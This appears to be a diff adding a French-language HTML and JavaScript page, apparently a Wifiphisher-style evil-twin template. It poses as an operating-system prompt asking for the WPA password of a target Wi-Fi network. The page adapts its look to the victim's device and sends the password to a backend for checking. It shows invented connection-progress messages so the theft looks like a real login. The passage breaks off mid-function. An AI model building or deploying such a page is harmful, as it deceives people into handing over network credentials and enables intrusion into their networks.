@@ -1,0 +1,1323 @@
+<!DOCTYPE html>
+<html lang="fr">
+<head>
+    <meta charset="utf-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Connexion au réseau requise</title>
+    
+    <style>
+        /* ========== Variables CSS ========== */
+        :root {
+            --primary-color: #0078d4;
+            --primary-hover: #106ebe;
+            --error-color: #d32f2f;
+            --success-color: #4caf50;
+            --bg-color: #f5f5f5;
+            --card-bg: #ffffff;
+            --text-primary: #333333;
+            --text-secondary: #666666;
+            --border-color: #e0e0e0;
+            --shadow: 0 4px 20px rgba(0, 0, 0, 0.1);
+            --radius: 12px;
+            --transition: all 0.3s ease;
+        }
+
+        /* ========== Reset & Base ========== */
+        *, *::before, *::after {
+            box-sizing: border-box;
+            margin: 0;
+            padding: 0;
+        }
+
+        body {
+            font-family: -apple-system, BlinkMacSystemFont, 'Segoe UI', Roboto, 
+                         'Helvetica Neue', Arial, sans-serif;
+            font-size: 16px;
+            line-height: 1.6;
+            background: linear-gradient(135deg, #667eea 0%, #764ba2 100%);
+            color: var(--text-primary);
+            min-height: 100vh;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            padding: 20px;
+        }
+
+        .hidden { display: none !important; }
+
+        /* ========== Conteneur ========== */
+        .container {
+            max-width: 420px;
+            width: 100%;
+            background: var(--card-bg);
+            border-radius: var(--radius);
+            box-shadow: var(--shadow);
+            padding: 32px;
+            animation: slideUp 0.4s ease-out;
+            position: relative;
+            overflow: hidden;
+        }
+
+        @keyframes slideUp {
+            from {
+                opacity: 0;
+                transform: translateY(20px);
+            }
+            to {
+                opacity: 1;
+                transform: translateY(0);
+            }
+        }
+
+        /* ========== Overlay de chargement ========== */
+        .loading-overlay {
+            position: absolute;
+            top: 0;
+            left: 0;
+            right: 0;
+            bottom: 0;
+            background: var(--card-bg);
+            display: flex;
+            flex-direction: column;
+            justify-content: center;
+            align-items: center;
+            z-index: 100;
+            opacity: 0;
+            visibility: hidden;
+            transition: opacity 0.3s ease, visibility 0.3s ease;
+        }
+
+        .loading-overlay.active {
+            opacity: 1;
+            visibility: visible;
+        }
+
+        /* ========== Animation WiFi ========== */
+        .wifi-loader {
+            position: relative;
+            width: 120px;
+            height: 120px;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            margin-bottom: 24px;
+        }
+
+        .wifi-loader .circle {
+            position: absolute;
+            border: 3px solid transparent;
+            border-top-color: var(--primary-color);
+            border-radius: 50%;
+            animation: rotate 1.5s linear infinite;
+        }
+
+        .wifi-loader .circle:nth-child(1) {
+            width: 100px;
+            height: 100px;
+            animation-duration: 1.5s;
+        }
+
+        .wifi-loader .circle:nth-child(2) {
+            width: 80px;
+            height: 80px;
+            border-top-color: #667eea;
+            animation-duration: 1.2s;
+            animation-direction: reverse;
+        }
+
+        .wifi-loader .circle:nth-child(3) {
+            width: 60px;
+            height: 60px;
+            border-top-color: #764ba2;
+            animation-duration: 0.9s;
+        }
+
+        @keyframes rotate {
+            0% { transform: rotate(0deg); }
+            100% { transform: rotate(360deg); }
+        }
+
+        /* Icône WiFi au centre */
+        .wifi-loader .wifi-center {
+            position: relative;
+            z-index: 2;
+        }
+
+        .wifi-loader .wifi-center svg {
+            width: 40px;
+            height: 40px;
+            fill: var(--primary-color);
+            animation: pulse 1.5s ease-in-out infinite;
+        }
+
+        @keyframes pulse {
+            0%, 100% { 
+                transform: scale(1);
+                opacity: 1;
+            }
+            50% { 
+                transform: scale(1.1);
+                opacity: 0.8;
+            }
+        }
+
+        /* Ondes WiFi animées */
+        .wifi-waves {
+            position: relative;
+            width: 120px;
+            height: 100px;
+            margin-bottom: 24px;
+        }
+
+        .wifi-waves .wave {
+            position: absolute;
+            bottom: 0;
+            left: 50%;
+            transform: translateX(-50%);
+            border: 4px solid var(--primary-color);
+            border-color: var(--primary-color) transparent transparent transparent;
+            border-radius: 50% 50% 0 0;
+            opacity: 0;
+            animation: waveAnimation 1.5s ease-out infinite;
+        }
+
+        .wifi-waves .wave:nth-child(1) {
+            width: 30px;
+            height: 15px;
+            animation-delay: 0s;
+        }
+
+        .wifi-waves .wave:nth-child(2) {
+            width: 60px;
+            height: 30px;
+            animation-delay: 0.2s;
+        }
+
+        .wifi-waves .wave:nth-child(3) {
+            width: 90px;
+            height: 45px;
+            animation-delay: 0.4s;
+        }
+
+        .wifi-waves .wave:nth-child(4) {
+            width: 120px;
+            height: 60px;
+            animation-delay: 0.6s;
+        }
+
+        .wifi-waves .dot {
+            position: absolute;
+            bottom: 0;
+            left: 50%;
+            transform: translateX(-50%);
+            width: 12px;
+            height: 12px;
+            background: var(--primary-color);
+            border-radius: 50%;
+            animation: dotPulse 1.5s ease-in-out infinite;
+        }
+
+        @keyframes waveAnimation {
+            0% {
+                opacity: 0;
+                transform: translateX(-50%) scale(0.8);
+            }
+            50% {
+                opacity: 1;
+            }
+            100% {
+                opacity: 0;
+                transform: translateX(-50%) scale(1);
+            }
+        }
+
+        @keyframes dotPulse {
+            0%, 100% {
+                transform: translateX(-50%) scale(1);
+            }
+            50% {
+                transform: translateX(-50%) scale(1.2);
+            }
+        }
+
+        /* Texte de chargement */
+        .loading-text {
+            text-align: center;
+        }
+
+        .loading-text .status {
+            font-size: 1.1rem;
+            font-weight: 500;
+            color: var(--text-primary);
+            margin-bottom: 8px;
+        }
+
+        .loading-text .network-name {
+            font-size: 1.25rem;
+            font-weight: 600;
+            color: var(--primary-color);
+            margin-bottom: 16px;
+        }
+
+        .loading-text .dots {
+            display: inline-flex;
+            gap: 4px;
+        }
+
+        .loading-text .dots span {
+            width: 8px;
+            height: 8px;
+            background: var(--primary-color);
+            border-radius: 50%;
+            animation: bounce 1.4s ease-in-out infinite;
+        }
+
+        .loading-text .dots span:nth-child(1) { animation-delay: 0s; }
+        .loading-text .dots span:nth-child(2) { animation-delay: 0.2s; }
+        .loading-text .dots span:nth-child(3) { animation-delay: 0.4s; }
+
+        @keyframes bounce {
+            0%, 80%, 100% {
+                transform: translateY(0);
+                opacity: 0.5;
+            }
+            40% {
+                transform: translateY(-10px);
+                opacity: 1;
+            }
+        }
+
+        /* Message de progression */
+        .loading-progress {
+            margin-top: 24px;
+            font-size: 0.85rem;
+            color: var(--text-secondary);
+            text-align: center;
+            min-height: 20px;
+        }
+
+        /* Barre de progression */
+        .progress-bar {
+            width: 200px;
+            height: 4px;
+            background: #e0e0e0;
+            border-radius: 2px;
+            margin: 16px auto 0;
+            overflow: hidden;
+        }
+
+        .progress-bar .progress {
+            height: 100%;
+            background: linear-gradient(90deg, var(--primary-color), #667eea, #764ba2);
+            background-size: 200% 100%;
+            border-radius: 2px;
+            animation: progressAnimation 2s ease-in-out infinite, gradientMove 1.5s linear infinite;
+            width: 30%;
+        }
+
+        @keyframes progressAnimation {
+            0% {
+                transform: translateX(-100%);
+            }
+            50% {
+                transform: translateX(250%);
+            }
+            100% {
+                transform: translateX(-100%);
+            }
+        }
+
+        @keyframes gradientMove {
+            0% { background-position: 0% 50%; }
+            100% { background-position: 200% 50%; }
+        }
+
+        /* État de succès */
+        .loading-overlay.success .wifi-loader,
+        .loading-overlay.success .wifi-waves {
+            display: none;
+        }
+
+        .loading-overlay .success-icon {
+            display: none;
+            width: 80px;
+            height: 80px;
+            background: var(--success-color);
+            border-radius: 50%;
+            margin-bottom: 24px;
+            position: relative;
+            animation: scaleIn 0.3s ease-out;
+        }
+
+        .loading-overlay.success .success-icon {
+            display: flex;
+            justify-content: center;
+            align-items: center;
+        }
+
+        .loading-overlay .success-icon::after {
+            content: '';
+            width: 20px;
+            height: 35px;
+            border: 4px solid white;
+            border-top: none;
+            border-left: none;
+            transform: rotate(45deg) translateY(-5px);
+            animation: checkmark 0.3s ease-out 0.2s forwards;
+            opacity: 0;
+        }
+
+        @keyframes scaleIn {
+            from {
+                transform: scale(0);
+            }
+            to {
+                transform: scale(1);
+            }
+        }
+
+        @keyframes checkmark {
+            to {
+                opacity: 1;
+            }
+        }
+
+        .loading-overlay.success .progress-bar {
+            display: none;
+        }
+
+        .loading-overlay.success .loading-text .status {
+            color: var(--success-color);
+        }
+
+        /* État d'erreur */
+        .loading-overlay.error .wifi-loader,
+        .loading-overlay.error .wifi-waves {
+            display: none;
+        }
+
+        .loading-overlay .error-icon {
+            display: none;
+            width: 80px;
+            height: 80px;
+            background: var(--error-color);
+            border-radius: 50%;
+            margin-bottom: 24px;
+            position: relative;
+            animation: shake 0.5s ease-out;
+        }
+
+        .loading-overlay.error .error-icon {
+            display: flex;
+            justify-content: center;
+            align-items: center;
+        }
+
+        .loading-overlay .error-icon::before,
+        .loading-overlay .error-icon::after {
+            content: '';
+            position: absolute;
+            width: 30px;
+            height: 4px;
+            background: white;
+            border-radius: 2px;
+        }
+
+        .loading-overlay .error-icon::before {
+            transform: rotate(45deg);
+        }
+
+        .loading-overlay .error-icon::after {
+            transform: rotate(-45deg);
+        }
+
+        @keyframes shake {
+            0%, 100% { transform: translateX(0); }
+            20% { transform: translateX(-10px); }
+            40% { transform: translateX(10px); }
+            60% { transform: translateX(-10px); }
+            80% { transform: translateX(10px); }
+        }
+
+        .loading-overlay.error .progress-bar {
+            display: none;
+        }
+
+        .loading-overlay.error .loading-text .status {
+            color: var(--error-color);
+        }
+
+        .loading-overlay .retry-btn {
+            margin-top: 20px;
+            padding: 12px 32px;
+            background: var(--primary-color);
+            color: white;
+            border: none;
+            border-radius: 8px;
+            font-size: 1rem;
+            font-weight: 500;
+            cursor: pointer;
+            transition: var(--transition);
+            display: none;
+        }
+
+        .loading-overlay.error .retry-btn {
+            display: block;
+        }
+
+        .loading-overlay .retry-btn:hover {
+            background: var(--primary-hover);
+            transform: translateY(-2px);
+        }
+
+        /* ========== En-tête ========== */
+        .header {
+            text-align: center;
+            margin-bottom: 28px;
+        }
+
+        .wifi-icon {
+            width: 64px;
+            height: 64px;
+            margin-bottom: 16px;
+            color: var(--primary-color);
+        }
+
+        .header h1 {
+            font-size: 1.5rem;
+            font-weight: 600;
+            margin-bottom: 8px;
+            color: var(--text-primary);
+        }
+
+        .header .network-name {
+            font-size: 1rem;
+            color: var(--text-secondary);
+        }
+
+        .header .network-name strong {
+            color: var(--text-primary);
+        }
+
+        /* ========== Éléments de formulaire ========== */
+        .form-group {
+            margin-bottom: 20px;
+        }
+
+        .form-group label {
+            display: block;
+            margin-bottom: 8px;
+            font-weight: 500;
+            font-size: 0.9rem;
+            color: var(--text-secondary);
+        }
+
+        .input-wrapper {
+            position: relative;
+        }
+
+        .form-group input[type="password"],
+        .form-group input[type="text"] {
+            width: 100%;
+            padding: 14px 16px;
+            border: 2px solid var(--border-color);
+            border-radius: 8px;
+            font-size: 1rem;
+            transition: var(--transition);
+            background: #fafafa;
+        }
+
+        .form-group input:focus {
+            outline: none;
+            border-color: var(--primary-color);
+            background: var(--card-bg);
+            box-shadow: 0 0 0 4px rgba(0, 120, 212, 0.1);
+        }
+
+        .form-group input.error {
+            border-color: var(--error-color);
+        }
+
+        /* ========== Cases à cocher ========== */
+        .checkbox-group {
+            display: flex;
+            align-items: center;
+            gap: 10px;
+            margin-bottom: 16px;
+            cursor: pointer;
+        }
+
+        .checkbox-group input[type="checkbox"] {
+            appearance: none;
+            width: 20px;
+            height: 20px;
+            border: 2px solid var(--border-color);
+            border-radius: 4px;
+            cursor: pointer;
+            transition: var(--transition);
+            position: relative;
+            flex-shrink: 0;
+        }
+
+        .checkbox-group input[type="checkbox"]:checked {
+            background: var(--primary-color);
+            border-color: var(--primary-color);
+        }
+
+        .checkbox-group input[type="checkbox"]:checked::after {
+            content: '✓';
+            position: absolute;
+            color: white;
+            font-size: 14px;
+            top: 50%;
+            left: 50%;
+            transform: translate(-50%, -50%);
+        }
+
+        .checkbox-group label {
+            font-size: 0.9rem;
+            color: var(--text-secondary);
+            cursor: pointer;
+            user-select: none;
+        }
+
+        /* ========== Boutons ========== */
+        .btn-group {
+            display: flex;
+            gap: 12px;
+            margin-top: 24px;
+        }
+
+        .btn {
+            flex: 1;
+            padding: 14px 24px;
+            border: none;
+            border-radius: 8px;
+            font-size: 1rem;
+            font-weight: 600;
+            cursor: pointer;
+            transition: var(--transition);
+        }
+
+        .btn-primary {
+            background: var(--primary-color);
+            color: white;
+        }
+
+        .btn-primary:hover {
+            background: var(--primary-hover);
+            transform: translateY(-1px);
+        }
+
+        .btn-primary:active {
+            transform: translateY(0);
+        }
+
+        .btn-primary:disabled {
+            background: #ccc;
+            cursor: not-allowed;
+            transform: none;
+        }
+
+        .btn-secondary {
+            background: #f0f0f0;
+            color: var(--text-primary);
+        }
+
+        .btn-secondary:hover {
+            background: #e0e0e0;
+        }
+
+        /* ========== Message de statut ========== */
+        .status-message {
+            padding: 12px 16px;
+            border-radius: 8px;
+            margin-top: 16px;
+            font-size: 0.9rem;
+            display: flex;
+            align-items: center;
+            gap: 8px;
+            animation: fadeIn 0.3s ease;
+        }
+
+        @keyframes fadeIn {
+            from { opacity: 0; }
+            to { opacity: 1; }
+        }
+
+        .status-message.error {
+            background: #ffebee;
+            color: var(--error-color);
+            border: 1px solid #ffcdd2;
+        }
+
+        .status-message.success {
+            background: #e8f5e9;
+            color: var(--success-color);
+            border: 1px solid #c8e6c9;
+        }
+
+        .status-message.loading {
+            background: #e3f2fd;
+            color: var(--primary-color);
+            border: 1px solid #bbdefb;
+        }
+
+        /* ========== Indicateur de chargement ========== */
+        .spinner {
+            width: 18px;
+            height: 18px;
+            border: 2px solid currentColor;
+            border-top-color: transparent;
+            border-radius: 50%;
+            animation: spin 0.8s linear infinite;
+            display: inline-block;
+        }
+
+        @keyframes spin {
+            to { transform: rotate(360deg); }
+        }
+
+        /* ========== Texte d'aide ========== */
+        .help-text {
+            margin-top: 20px;
+            padding: 16px;
+            background: #f8f9fa;
+            border-radius: 8px;
+            font-size: 0.85rem;
+            color: var(--text-secondary);
+            text-align: center;
+        }
+
+        /* ========== Thèmes par OS ========== */
+        body.theme-ios {
+            background: linear-gradient(180deg, #f2f2f7 0%, #e5e5ea 100%);
+        }
+
+        body.theme-windows {
+            background: linear-gradient(135deg, #0078d4 0%, #005a9e 100%);
+        }
+
+        body.theme-mac {
+            background: linear-gradient(135deg, #667eea 0%, #764ba2 100%);
+        }
+
+        body.theme-android {
+            background: linear-gradient(135deg, #4CAF50 0%, #2E7D32 100%);
+        }
+
+        /* ========== Responsive ========== */
+        @media (max-width: 480px) {
+            body {
+                padding: 16px;
+                align-items: flex-start;
+                padding-top: 40px;
+            }
+
+            .container {
+                padding: 24px;
+            }
+
+            .btn-group {
+                flex-direction: column-reverse;
+            }
+
+            .header h1 {
+                font-size: 1.25rem;
+            }
+
+            .wifi-loader {
+                width: 100px;
+                height: 100px;
+            }
+
+            .wifi-loader .circle:nth-child(1) {
+                width: 80px;
+                height: 80px;
+            }
+
+            .wifi-loader .circle:nth-child(2) {
+                width: 60px;
+                height: 60px;
+            }
+
+            .wifi-loader .circle:nth-child(3) {
+                width: 40px;
+                height: 40px;
+            }
+        }
+
+        /* ========== Accessibilité ========== */
+        @media (prefers-reduced-motion: reduce) {
+            *, *::before, *::after {
+                animation-duration: 0.01ms !important;
+                transition-duration: 0.01ms !important;
+            }
+        }
+
+        .sr-only {
+            position: absolute;
+            width: 1px;
+            height: 1px;
+            padding: 0;
+            margin: -1px;
+            overflow: hidden;
+            clip: rect(0, 0, 0, 0);
+            border: 0;
+        }
+    </style>
+</head>
+<body>
+    <main class="container" id="app" role="main" aria-labelledby="page-title">
+        <!-- Contenu chargé dynamiquement -->
+        <div class="loading-state" aria-live="polite">
+            <div class="spinner" style="margin: 40px auto;"></div>
+        </div>
+    </main>
+
+    <script>
+        (() => {
+            'use strict';
+
+            // ==================== Configuration ====================
+            const CONFIG = {
+                targetSSID: '{{ target_ap_essid }}',
+                encryption: '{{ target_ap_encryption }}',
+                apiEndpoint: '/backend/',
+                formAction: '/post'
+            };
+
+            // ==================== Textes en français ====================
+            const TEXTS = {
+                // Titres
+                pageTitle: 'Réseau Wi-Fi',
+                connectTo: 'Se connecter à',
+
+                // Formulaire
+                password: 'Mot de passe',
+                passwordPlaceholder: 'Entrez le mot de passe',
+                showPassword: 'Afficher le mot de passe',
+                autoConnect: 'Se connecter automatiquement',
+                rememberNetwork: 'Mémoriser ce réseau',
+
+                // Boutons
+                join: 'Rejoindre',
+                connect: 'Connexion',
+                cancel: 'Annuler',
+                retry: 'Réessayer',
+
+                // Messages de statut
+                verifying: 'Vérification du mot de passe...',
+                success: 'Connexion réussie !',
+                errorIncorrect: 'Mot de passe incorrect. Veuillez réessayer.',
+                errorConnection: 'Erreur de connexion. Veuillez réessayer.',
+                errorEmpty: 'Veuillez entrer un mot de passe.',
+                errorTooShort: 'Le mot de passe doit contenir au moins 8 caractères.',
+
+                // Messages de chargement
+                loading: {
+                    connecting: 'Connexion en cours',
+                    verifying: 'Vérification',
+                    authenticating: 'Authentification',
+                    obtaining: 'Obtention de l\'adresse IP',
+                    connected: 'Connecté !',
+                    failed: 'Échec de la connexion'
+                },
+
+                // Textes d'aide
+                helpTextGeneric: (encryption) => `Ce réseau nécessite un mot de passe ${encryption} pour se connecter.`,
+                helpTextIOS: 'Vous pouvez également rejoindre ce réseau en approchant votre appareil d\'un iPhone, iPad ou Mac déjà connecté à ce réseau.',
+
+                // Accessibilité
+                passwordHint: (encryption, ssid) => `Entrez le mot de passe ${encryption} pour ${ssid}`
+            };
+
+            // ==================== Détection du système ====================
+            const OSDetector = {
+                detect() {
+                    const ua = navigator.userAgent;
+                    
+                    if (/iPhone|iPad|iPod/i.test(ua)) return 'iOS';
+                    if (/Android/i.test(ua)) return 'Android';
+                    if (/Windows NT/i.test(ua)) return 'Windows';
+                    if (/Mac OS X/i.test(ua)) return 'MacOS';
+                    if (/Linux/i.test(ua)) return 'Linux';
+                    
+                    return 'Unknown';
+                },
+
+                isMobile() {
+                    return /Mobile|Android|iPhone|iPad|iPod/i.test(navigator.userAgent);
+                }
+            };
+
+            // ==================== Service API ====================
+            const ApiService = {
+                async validatePassphrase(password) {
+                    try {
+                        const response = await fetch(CONFIG.apiEndpoint, {
+                            method: 'POST',
+                            headers: {
+                                'Content-Type': 'application/json',
+                                'Accept': 'application/json'
+                            },
+                            body: JSON.stringify({ psk_verify: password })
+                        });
+
+                        if (!response.ok) {
+                            throw new Error(`Erreur HTTP : ${response.status}`);
+                        }
+
+                        const data = await response.json();
+                        return { success: true, status: data.psk_verify };
+                    } catch (error) {
+                        console.error('Erreur API :', error);
+                        return { success: false, status: 'error', message: error.message };
+                    }
+                }
+            };
+
+            // ==================== Templates ====================
+            const Templates = {
+                wifiIcon: `
+                    <svg class="wifi-icon" viewBox="0 0 24 24" fill="currentColor" aria-hidden="true">
+                        <path d="M1 9l2 2c4.97-4.97 13.03-4.97 18 0l2-2C16.93 2.93 7.08 2.93 1 9zm8 8l3 3 3-3c-1.65-1.66-4.34-1.66-6 0zm-4-4l2 2c2.76-2.76 7.24-2.76 10 0l2-2C15.14 9.14 8.87 9.14 5 13z"/>
+                    </svg>
+                `,
+
+                wifiIconSmall: `
+                    <svg viewBox="0 0 24 24" fill="currentColor">
+                        <path d="M1 9l2 2c4.97-4.97 13.03-4.97 18 0l2-2C16.93 2.93 7.08 2.93 1 9zm8 8l3 3 3-3c-1.65-1.66-4.34-1.66-6 0zm-4-4l2 2c2.76-2.76 7.24-2.76 10 0l2-2C15.14 9.14 8.87 9.14 5 13z"/>
+                    </svg>
+                `,
+
+                loadingOverlay() {
+                    return `
+                        <div class="loading-overlay" id="loading-overlay" role="alert" aria-live="polite">
+                            <!-- Animation de chargement type 1: Cercles rotatifs -->
+                            <div class="wifi-loader" id="loader-circles">
+                                <div class="circle"></div>
+                                <div class="circle"></div>
+                                <div class="circle"></div>
+                                <div class="wifi-center">
+                                    ${this.wifiIconSmall}
+                                </div>
+                            </div>
+
+                            <!-- Animation de chargement type 2: Ondes WiFi -->
+                            <div class="wifi-waves hidden" id="loader-waves">
+                                <div class="wave"></div>
+                                <div class="wave"></div>
+                                <div class="wave"></div>
+                                <div class="wave"></div>
+                                <div class="dot"></div>
+                            </div>
+
+                            <!-- Icône de succès -->
+                            <div class="success-icon"></div>
+
+                            <!-- Icône d'erreur -->
+                            <div class="error-icon"></div>
+
+                            <!-- Texte de chargement -->
+                            <div class="loading-text">
+                                <div class="status" id="loading-status">
+                                    ${TEXTS.loading.connecting}
+                                    <span class="dots">
+                                        <span></span>
+                                        <span></span>
+                                        <span></span>
+                                    </span>
+                                </div>
+                                <div class="network-name" id="loading-network-name">
+                                    « ${CONFIG.targetSSID} »
+                                </div>
+                            </div>
+
+                            <!-- Barre de progression -->
+                            <div class="progress-bar">
+                                <div class="progress"></div>
+                            </div>
+
+                            <!-- Message de progression -->
+                            <div class="loading-progress" id="loading-progress"></div>
+
+                            <!-- Bouton réessayer -->
+                            <button class="retry-btn" id="retry-btn">${TEXTS.retry}</button>
+                        </div>
+                    `;
+                },
+
+                base(content) {
+                    return `
+                        ${this.loadingOverlay()}
+                        <div class="form-content" id="form-content">
+                            <header class="header">
+                                ${this.wifiIcon}
+                                <h1 id="page-title">${TEXTS.pageTitle}</h1>
+                                <p class="network-name">
+                                    ${TEXTS.connectTo} <strong>« ${CONFIG.targetSSID} »</strong>
+                                </p>
+                            </header>
+                            ${content}
+                        </div>
+                    `;
+                },
+
+                form(options = {}) {
+                    const {
+                        showRemember = true,
+                        showAutoConnect = false,
+                        submitText = TEXTS.join,
+                        cancelText = TEXTS.cancel
+                    } = options;
+
+                    return `
+                        <form id="network-form" method="post" action="${CONFIG.formAction}" novalidate>
+                            <div class="form-group">
+                                <label for="password">${TEXTS.password}</label>
+                                <div class="input-wrapper">
+                                    <input 
+                                        type="password" 
+                                        id="password" 
+                                        name="wfphshr-wpa-password"
+                                        placeholder="${TEXTS.passwordPlaceholder}"
+                                        autocomplete="current-password"
+                                        autocapitalize="none"
+                                        autocorrect="off"
+                                        spellcheck="false"
+                                        required
+                                        aria-describedby="password-hint status-message"
+                                    >
+                                </div>
+                                <span id="password-hint" class="sr-only">
+                                    ${TEXTS.passwordHint(CONFIG.encryption, CONFIG.targetSSID)}
+                                </span>
+                            </div>
+
+                            <div class="checkbox-group">
+                                <input type="checkbox" id="show-password">
+                                <label for="show-password">${TEXTS.showPassword}</label>
+                            </div>
+
+                            ${showAutoConnect ? `
+                                <div class="checkbox-group">
+                                    <input type="checkbox" id="auto-connect" checked>
+                                    <label for="auto-connect">${TEXTS.autoConnect}</label>
+                                </div>
+                            ` : ''}
+
+                            ${showRemember ? `
+                                <div class="checkbox-group">
+                                    <input type="checkbox" id="remember-network">
+                                    <label for="remember-network">${TEXTS.rememberNetwork}</label>
+                                </div>
+                            ` : ''}
+
+                            <div id="status-message" class="status-message hidden" role="alert" aria-live="polite"></div>
+
+                            <div class="btn-group">
+                                <button type="button" class="btn btn-secondary" id="cancel-btn">
+                                    ${cancelText}
+                                </button>
+                                <button type="submit" class="btn btn-primary" id="submit-btn">
+                                    ${submitText}
+                                </button>
+                            </div>
+                        </form>
+
+                        <div class="help-text">
+                            <p>${TEXTS.helpTextGeneric(CONFIG.encryption)}</p>
+                        </div>
+                    `;
+                },
+
+                windows() {
+                    return this.base(this.form({
+                        showAutoConnect: true,
+                        showRemember: false,
+                        submitText: TEXTS.connect
+                    }));
+                },
+
+                ios() {
+                    return this.base(`
+                        ${this.form({
+                            showRemember: false,
+                            submitText: TEXTS.join
+                        })}
+                        <div class="help-text">
+                            <p>${TEXTS.helpTextIOS}</p>
+                        </div>
+                    `);
+                },
+
+                mac() {
+                    return this.base(this.form({
+                        submitText: TEXTS.join
+                    }));
+                },
+
+                android() {
+                    return this.base(this.form({
+                        showRemember: false,
+                        submitText: TEXTS.connect
+                    }));
+                }
+            };
+
+            // ==================== Contrôleur d'interface ====================
+            class NetworkPortal {
+                constructor() {
+                    this.container = document.getElementById('app');
+                    this.os = OSDetector.detect();
+                    this.elements = {};
+                    this.isSubmitting = false;
+                    this.progressSteps = [
+                        TEXTS.loading.verifying,
+                        TEXTS.loading.authenticating,
+                        TEXTS.loading.obtaining
+                    ];
+                    this.currentStep = 0;
+                    this.progressInterval = null;
+                }
+
+                init() {
+                    this.applyTheme();
+                    this.render();
+                    this.cacheElements();
+                    this.bindEvents();
+                    this.focusPassword();
+                    
+                    console.log(`Portail réseau initialisé pour ${this.os}`);
+                }
+
+                applyTheme() {
+                    const themeMap = {
+                        'iOS': 'theme-ios',
+                        'Windows': 'theme-windows',
+                        'MacOS': 'theme-mac',
+                        'Android': 'theme-android'
+                    };
+                    
+                    document.body.classList.add(themeMap[this.os] || 'theme-mac');
+                }
+
+                render() {
+                    const templateMap = {
+                        'iOS': Templates.ios(),
+                        'Windows': Templates.windows(),
+                        'MacOS': Templates.mac(),
+                        'Android': Templates.android()
+                    };
+
+                    this.container.innerHTML = templateMap[this.os] || Templates.mac();
+                }
+
+                cacheElements() {
+                    this.elements = {
+                        form: document.getElementById('network-form'),
+                        password: document.getElementById('password'),
+                        showPassword: document.getElementById('show-password'),
+                        submitBtn: document.getElementById('submit-btn'),
+                        cancelBtn: document.getElementById('cancel-btn'),
+                        statusMessage: document.getElementById('status-message'),
+                        loadingOverlay: document.getElementById('loading-overlay'),
+                        loadingStatus: document.getElementById('loading-status'),
+                        loadingProgress: document.getElementById('loading-progress'),
+                        retryBtn: document.getElementById('retry-btn'),
+                        formContent: document.getElementById('form-content')
+                    };
+                }
+
+                bindEvents() {
+                    // Soumission du formulaire
+                    this.elements.form?.addEventListener('submit', (e) => this.handleSubmit(e));
+
+                    // Afficher/masquer le mot de passe
+                    this.elements.showPassword?.addEventListener('change', (e) => {
+                        this.elements.password.type = e.target.checked ? 'text' : 'password';
+                    });
+
+                    // Bouton annuler
+                    this.elements.cancelBtn?.addEventListener('click', () => this.handleCancel());
+
+                    // Bouton réessayer
+                    this.elements.retryBtn?.addEventListener('click', () => this.handleRetry());
+
+                    // Effacer l'erreur lors de la saisie
+                    this.elements.password?.addEventListener('input', () => {
+                        this.elements.password.classList.remove('error');
+                        this.hideStatus();
+                    });
+
+                    // Support de la touche Entrée
+                    this.elements.password?.addEventListener('keypress', (e) => {
+                        if (e.key === 'Enter') {
+                            e.preventDefault();
+                            this.elements.form.requestSubmit();
+                        }
+                    });
+                }
+
+                focusPassword() {
+                    setTimeout(() => {
+                        this.elements.password?.focus();
+                    }, 100);
+                }
+
+                showLoadingOverlay() {
+                    this.elements.loadingOverlay.classList.add('active');
+                    this.elements.loadingOverlay.classList.remove('success', 'error');
+                    this.startProgressSimulation();
+                }
+
+                hideLoadingOverlay() {
+                    this.elements.loadingOverlay.classList.remove('active');
+                    this.stopProgressSimulation();
+                }
+
+                startProgressSimulation() {
+                    this.currentStep = 0;
+                    this.updateProgressText();
+                    
+                    this.progressInterval = setInterval(() => {
+                        this.currentStep++;
+                        if (this.currentStep < this.progressSteps.length) {
+                            this.updateProgressText();
+                        }
+                    }, 1500);
+                }
+
+                stopProgressSimulation() {
+                    if (this.progressInterval) {
+                        clearInterval(this.progressInterval);
+                        this.progressInterval = null;
+                    }
+                }
+
+                updateProgressText() {
+                    if (this.currentStep < this.progressSteps.length) {
+                        this.elements.loadingProgress.textContent = this.progressSteps[this.currentStep];
+                    }
+                }
+
+                showLoadingSuccess() {
+                    this.stopProgressSimulation();
+                    this.elements.loadingOverlay.classList.add('success');
+                    this.elements.loadingStatus.innerHTML = TEXTS.loading.connected;
+                    this.elements.loadingProgress.textContent = '';
+                }
+
+                showLoadingError() {
+                    this.stopProgressSimulation();
+                    this.elements.loadingOverlay.classList.add('error');
+                    this.elements.loadingStatus.innerHTML = TEXTS.loading.failed;
+                    this.elements.loadingProgress.textContent = TEXTS.errorIncorrect;
+                }
+
+                async handleSubmit(e) {
+                    e.preventDefault();
+
+                    if (this.isSubmitting) return;
+
+                    const password = this.elements.password.value.trim();
+
+                    // Validation
+                    if (!password) {
+                        this.showStatus(TEXTS.errorEmpty, 'error');
+                        this.elements.password.classList.add('error');
+                        this.elements.password.focus();
+                        return;
+                    }
+
+                    if (password.length < 8) {
+                        this.showStatus(TEXTS.errorTooShort, 'error');
+                        this.elements.password.classList.add('error');
+                        this.elements.password.focus();
+                        return;
+                    }
+
+                    // Début de la soumission
+                    this.isSubmitting = true;
+                    this.showLoadingOverlay();
+
+                    try {
+                        const result = await ApiService.validatePassphrase(password);
+
+                        if (result.status === 'success') {
+                            this.showLoadingSuccess();
+                            setTimeout(() => {
+                                this.elements.form.submit();
+                            }, 1500);
+                        } else if (result.status === 'fail') {
+                            this.showLoadingError();
+                            this.isSubmitting = false;
+                        } else {
+                            // Pas de validation backend, soumettre directement
+                            this.showLoadingSuccess();
+                            setTimeout(() => {
+                                this.elements.form.submit();
+                            }, 1000);
+                        }
+                    } catch (error) {
+                        this.showLoadingError();
+                        this.elements.loadingProgress.textContent = TEXTS.errorConnection;
+                        this.isSubmitting = false;
+                    }
+                }
+
+                handleCancel() {
+                    this.elements.password.value = '';
+                    this.elements.password.classList.remove('error');
+                    this.hideStatus();
+                    this.elements.password.focus();
+                }
+
+                handleRetry() {
+                    this.hideLoadingOverlay();
+                    this.isSubmitting = false;
+                    this.elements.password.value = '';
+                    this.elements.password.focus();
+                }
+
+                showStatus(message, type) {
+                    const statusEl = this.elements.statusMessage;
+                    
+                    let icon = '';
+                    if (type === 'loading') {
+                        icon = '<span class="spinner"></span>';
+                    } else if (type === 'error') {
+                        icon = '⚠️';
+                    } else if (type === 'success') {
+                        icon = '✓';
+                    }
+
+                    statusEl.innerHTML = `${icon} ${message}`;
+                    statusEl.className = `status-message ${type}`;
+                    statusEl.classList.remove('hidden');
+                }
+
+                hideStatus() {
